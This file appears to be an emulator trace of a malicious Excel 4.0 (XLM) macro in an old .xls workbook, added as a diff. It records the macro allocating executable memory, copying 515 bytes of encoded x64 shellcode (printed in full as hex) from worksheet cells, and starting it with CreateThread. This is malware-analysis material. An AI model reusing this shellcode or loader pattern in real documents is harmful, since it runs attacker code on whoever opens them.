@@ -1,0 +1,201 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Macro1!CV1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Macro1!CV1
+XLM:CV1                                          , FullEvaluation    , CW1()
+XLM:CW1                                          , FullEvaluation    , BYTES[20](48 31 C9 48 81 E9 C6 FF FF FF 48 8D 05 EF FF FF FF 48 BB C7)
+XLM:CW2                                          , FullEvaluation    , BYTES[20](17 FA 8E B6 20 67 D4 48 31 58 27 48 2D F8 FF FF FF E2 F4 3B)
+XLM:CW3                                          , FullEvaluation    , BYTES[20](5F 79 6A 46 C8 A7 D4 C7 17 BB DF F7 70 35 85 91 5F CB 5C D3)
+XLM:CW4                                          , FullEvaluation    , BYTES[20](68 EC 86 A7 5F 71 DC AE 68 EC 86 E7 5F 71 FC E6 68 68 63 8D)
+XLM:CW5                                          , FullEvaluation    , BYTES[20](5D B7 BF 7F 68 56 14 6B 2B 9B F2 B4 0C 47 95 06 DE F7 CF B7)
+XLM:CW6                                          , FullEvaluation    , BYTES[20](E1 85 39 95 56 AB C6 3D 72 47 5F 85 2B B2 8F 66 AB E7 5C C7)
+XLM:CW7                                          , FullEvaluation    , BYTES[20](17 FA C6 33 E0 13 B3 8F 16 2A DE 3D 68 7F 90 4C 57 DA C7 B7)
+XLM:CW8                                          , FullEvaluation    , BYTES[20](F0 84 82 8F E8 33 CF 3D 14 EF 9C C6 C1 B7 BF 7F 68 56 14 6B)
+XLM:CW9                                          , FullEvaluation    , BYTES[20](56 3B 47 BB 61 66 15 FF F7 8F 7F FA 23 2B F0 CF 52 C3 5F C3)
+XLM:CW10                                         , FullEvaluation    , BYTES[20](F8 3F 90 4C 57 DE C7 B7 F0 01 95 4C 1B B2 CA 3D 60 7B 9D C6)
+XLM:CW11                                         , FullEvaluation    , BYTES[20](C7 BB 05 B2 A8 2F D5 17 56 A2 CF EE 7E 3E 8E 86 4F BB D7 F7)
+XLM:CW12                                         , FullEvaluation    , BYTES[20](7A 2F 57 2B 37 BB DC 49 C0 3F 95 9E 4D B2 05 A4 C9 30 2B 38)
+XLM:CW13                                         , FullEvaluation    , BYTES[20](E8 A7 C7 08 57 14 E6 98 24 C8 8E B6 61 31 9D 4E F1 B2 0F 5A)
+XLM:CW14                                         , FullEvaluation    , BYTES[20](80 66 D4 C7 5E 73 6B FF 9C 65 D4 D6 4B 3A 26 A7 3F 26 80 8E)
+XLM:CW15                                         , FullEvaluation    , BYTES[20](9E 1E C2 3F D1 26 6E 8B 60 DC 89 49 F5 2B 5D 2D 7F FB 8F B6)
+XLM:CW16                                         , FullEvaluation    , BYTES[20](20 3E 95 7D 3E 7A E5 B6 DF B2 84 97 5A CB 47 FB 11 A7 9C 38)
+XLM:CW17                                         , FullEvaluation    , BYTES[20](D7 B2 07 74 68 98 14 8F 9E 3B CF 0C CA 68 0B 27 E8 2F C6 3F)
+XLM:CW18                                         , FullEvaluation    , BYTES[20](E7 0D C4 86 4F B6 07 54 68 EE 2D 86 AD 63 2B C2 41 98 01 8F)
+XLM:CW19                                         , FullEvaluation    , BYTES[20](96 3E CE B4 20 67 9D 7F 74 97 EA B6 20 67 D4 C7 56 AA CF E6)
+XLM:CW20                                         , FullEvaluation    , BYTES[20](68 EE 36 90 40 AD C3 87 E0 0D D9 9E 56 AA 6C 4A 46 A0 90 E3)
+XLM:CW21                                         , FullEvaluation    , BYTES[20](43 FB 8F FE AD 23 F0 DF D1 FA E6 FE A9 81 82 97 56 AA CF E6)
+XLM:CW22                                         , FullEvaluation    , BYTES[20](61 37 9D 38 D7 BB DE FF DF AF 99 4E D6 B6 07 77 61 DD AD 0B)
+XLM:CW23                                         , FullEvaluation    , BYTES[20](28 7C 71 63 68 56 06 8F E8 30 05 B8 61 DD DC 40 0A 9A 71 63)
+XLM:CW24                                         , FullEvaluation    , BYTES[20](9B 97 61 65 41 BB 34 10 B5 DA 49 38 C2 B2 0D 72 08 5B D2 BB)
+XLM:CW25                                         , FullEvaluation    , BYTES[20](1D 7A 75 56 55 62 6F 80 04 88 E1 DC 20 3E 95 4E CD 05 5B B6)
+XLM:CW26                                         , FullEvaluation    , BYTES[3](20 67 D4)
+XLM:CW27                                         , FullEvaluation    , RETURN()
+XLM:CV2                                          , HostAction        , CALL("Kernel32","VirtualAlloc","JJJJJ",1342177280,319,12288,64)
+WINRT                                            , CallDLL           , kernel32.VirtualAlloc(lpAddress=0x50000000,dwSize=319,flAllocationType=0x3000,flProtect=0x40) -> 0x50000000 [FullEvaluation]
+XLM:CV3                                          , FullEvaluation    , SELECT(CW1:A1000:IV1000:CW1:CW65536,CW1)
+XLM:CV4                                          , FullEvaluation    , SET.VALUE(CU1,0)
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177280,BYTES[20](48 31 C9 48 81 E9 C6 FF FF FF 48 8D 05 EF FF FF FF 48 BB C7),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x50000000,Source=BYTES[20](48 31 C9 48 81 E9 C6 FF FF FF 48 8D 05 EF FF FF FF 48 BB C7),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,1)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177300,BYTES[20](17 FA 8E B6 20 67 D4 48 31 58 27 48 2D F8 FF FF FF E2 F4 3B),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x50000014,Source=BYTES[20](17 FA 8E B6 20 67 D4 48 31 58 27 48 2D F8 FF FF FF E2 F4 3B),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,2)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177320,BYTES[20](5F 79 6A 46 C8 A7 D4 C7 17 BB DF F7 70 35 85 91 5F CB 5C D3),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x50000028,Source=BYTES[20](5F 79 6A 46 C8 A7 D4 C7 17 BB DF F7 70 35 85 91 5F CB 5C D3),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,3)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177340,BYTES[20](68 EC 86 A7 5F 71 DC AE 68 EC 86 E7 5F 71 FC E6 68 68 63 8D),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x5000003c,Source=BYTES[20](68 EC 86 A7 5F 71 DC AE 68 EC 86 E7 5F 71 FC E6 68 68 63 8D),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,4)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177360,BYTES[20](5D B7 BF 7F 68 56 14 6B 2B 9B F2 B4 0C 47 95 06 DE F7 CF B7),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x50000050,Source=BYTES[20](5D B7 BF 7F 68 56 14 6B 2B 9B F2 B4 0C 47 95 06 DE F7 CF B7),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,5)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177380,BYTES[20](E1 85 39 95 56 AB C6 3D 72 47 5F 85 2B B2 8F 66 AB E7 5C C7),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x50000064,Source=BYTES[20](E1 85 39 95 56 AB C6 3D 72 47 5F 85 2B B2 8F 66 AB E7 5C C7),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,6)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177400,BYTES[20](17 FA C6 33 E0 13 B3 8F 16 2A DE 3D 68 7F 90 4C 57 DA C7 B7),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x50000078,Source=BYTES[20](17 FA C6 33 E0 13 B3 8F 16 2A DE 3D 68 7F 90 4C 57 DA C7 B7),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,7)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177420,BYTES[20](F0 84 82 8F E8 33 CF 3D 14 EF 9C C6 C1 B7 BF 7F 68 56 14 6B),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x5000008c,Source=BYTES[20](F0 84 82 8F E8 33 CF 3D 14 EF 9C C6 C1 B7 BF 7F 68 56 14 6B),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,8)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177440,BYTES[20](56 3B 47 BB 61 66 15 FF F7 8F 7F FA 23 2B F0 CF 52 C3 5F C3),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x500000a0,Source=BYTES[20](56 3B 47 BB 61 66 15 FF F7 8F 7F FA 23 2B F0 CF 52 C3 5F C3),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,9)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177460,BYTES[20](F8 3F 90 4C 57 DE C7 B7 F0 01 95 4C 1B B2 CA 3D 60 7B 9D C6),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x500000b4,Source=BYTES[20](F8 3F 90 4C 57 DE C7 B7 F0 01 95 4C 1B B2 CA 3D 60 7B 9D C6),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,10)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177480,BYTES[20](C7 BB 05 B2 A8 2F D5 17 56 A2 CF EE 7E 3E 8E 86 4F BB D7 F7),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x500000c8,Source=BYTES[20](C7 BB 05 B2 A8 2F D5 17 56 A2 CF EE 7E 3E 8E 86 4F BB D7 F7),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,11)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177500,BYTES[20](7A 2F 57 2B 37 BB DC 49 C0 3F 95 9E 4D B2 05 A4 C9 30 2B 38),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x500000dc,Source=BYTES[20](7A 2F 57 2B 37 BB DC 49 C0 3F 95 9E 4D B2 05 A4 C9 30 2B 38),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,12)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177520,BYTES[20](E8 A7 C7 08 57 14 E6 98 24 C8 8E B6 61 31 9D 4E F1 B2 0F 5A),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x500000f0,Source=BYTES[20](E8 A7 C7 08 57 14 E6 98 24 C8 8E B6 61 31 9D 4E F1 B2 0F 5A),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,13)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177540,BYTES[20](80 66 D4 C7 5E 73 6B FF 9C 65 D4 D6 4B 3A 26 A7 3F 26 80 8E),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x50000104,Source=BYTES[20](80 66 D4 C7 5E 73 6B FF 9C 65 D4 D6 4B 3A 26 A7 3F 26 80 8E),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,14)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177560,BYTES[20](9E 1E C2 3F D1 26 6E 8B 60 DC 89 49 F5 2B 5D 2D 7F FB 8F B6),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x50000118,Source=BYTES[20](9E 1E C2 3F D1 26 6E 8B 60 DC 89 49 F5 2B 5D 2D 7F FB 8F B6),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,15)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177580,BYTES[20](20 3E 95 7D 3E 7A E5 B6 DF B2 84 97 5A CB 47 FB 11 A7 9C 38),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x5000012c,Source=BYTES[20](20 3E 95 7D 3E 7A E5 B6 DF B2 84 97 5A CB 47 FB 11 A7 9C 38),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,16)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177600,BYTES[20](D7 B2 07 74 68 98 14 8F 9E 3B CF 0C CA 68 0B 27 E8 2F C6 3F),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x50000140,Source=BYTES[20](D7 B2 07 74 68 98 14 8F 9E 3B CF 0C CA 68 0B 27 E8 2F C6 3F),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,17)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177620,BYTES[20](E7 0D C4 86 4F B6 07 54 68 EE 2D 86 AD 63 2B C2 41 98 01 8F),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x50000154,Source=BYTES[20](E7 0D C4 86 4F B6 07 54 68 EE 2D 86 AD 63 2B C2 41 98 01 8F),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,18)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177640,BYTES[20](96 3E CE B4 20 67 9D 7F 74 97 EA B6 20 67 D4 C7 56 AA CF E6),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x50000168,Source=BYTES[20](96 3E CE B4 20 67 9D 7F 74 97 EA B6 20 67 D4 C7 56 AA CF E6),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,19)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177660,BYTES[20](68 EE 36 90 40 AD C3 87 E0 0D D9 9E 56 AA 6C 4A 46 A0 90 E3),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x5000017c,Source=BYTES[20](68 EE 36 90 40 AD C3 87 E0 0D D9 9E 56 AA 6C 4A 46 A0 90 E3),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,20)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177680,BYTES[20](43 FB 8F FE AD 23 F0 DF D1 FA E6 FE A9 81 82 97 56 AA CF E6),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x50000190,Source=BYTES[20](43 FB 8F FE AD 23 F0 DF D1 FA E6 FE A9 81 82 97 56 AA CF E6),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,21)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177700,BYTES[20](61 37 9D 38 D7 BB DE FF DF AF 99 4E D6 B6 07 77 61 DD AD 0B),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x500001a4,Source=BYTES[20](61 37 9D 38 D7 BB DE FF DF AF 99 4E D6 B6 07 77 61 DD AD 0B),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,22)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177720,BYTES[20](28 7C 71 63 68 56 06 8F E8 30 05 B8 61 DD DC 40 0A 9A 71 63),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x500001b8,Source=BYTES[20](28 7C 71 63 68 56 06 8F E8 30 05 B8 61 DD DC 40 0A 9A 71 63),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,23)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177740,BYTES[20](9B 97 61 65 41 BB 34 10 B5 DA 49 38 C2 B2 0D 72 08 5B D2 BB),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x500001cc,Source=BYTES[20](9B 97 61 65 41 BB 34 10 B5 DA 49 38 C2 B2 0D 72 08 5B D2 BB),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,24)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177760,BYTES[20](1D 7A 75 56 55 62 6F 80 04 88 E1 DC 20 3E 95 4E CD 05 5B B6),20)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x500001e0,Source=BYTES[20](1D 7A 75 56 55 62 6F 80 04 88 E1 DC 20 3E 95 4E CD 05 5B B6),Length=20) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,25)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177780,BYTES[3](20 67 D4),3)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x500001f4,Source=BYTES[3](20 67 D4),Length=3) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,26)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [true]
+XLM:CV6                                          , HostAction        , 	CALL("kernel32","RtlCopyMemory","JJCJ",1342177800,BYTES[13](27 4D 61 63 72 6F 31 27 21 43 57 32 37),1)
+WINRT                                            , CallDLL           , kernel32.RtlCopyMemory(Destination=0x50000208,Source=BYTES[13](27 4D 61 63 72 6F 31 27 21 43 57 32 37),Length=1) -> void [FullEvaluation]
+XLM:CV7                                          , FullEvaluation    , 	SET.VALUE(CU1,27)
+XLM:CV8                                          , FullEvaluation    , 	SELECT(,"R[1]C")
+XLM:CV9                                          , FullEvaluation    , NEXT
+XLM:CV5                                          , FullEvaluation    , WHILE(LEN(ACTIVE.CELL())>0) -> [false]
+XLM:CV10                                         , HostAction        , CALL("Kernel32","CreateThread","JJJJJJJ",0,0,1342177280,0,0,0)
+WINRT                                            , CallDLL           , kernel32.CreateThread(lpThreadAttributes=0x0,dwStackSize=0,lpStartAddress=0x50000000,lpParameter=0x0,dwCreationFlags=0x0,lpThreadId=0x0) -> 0x1 [FullEvaluation]
+XLM:CV12                                         , End               , HALT()
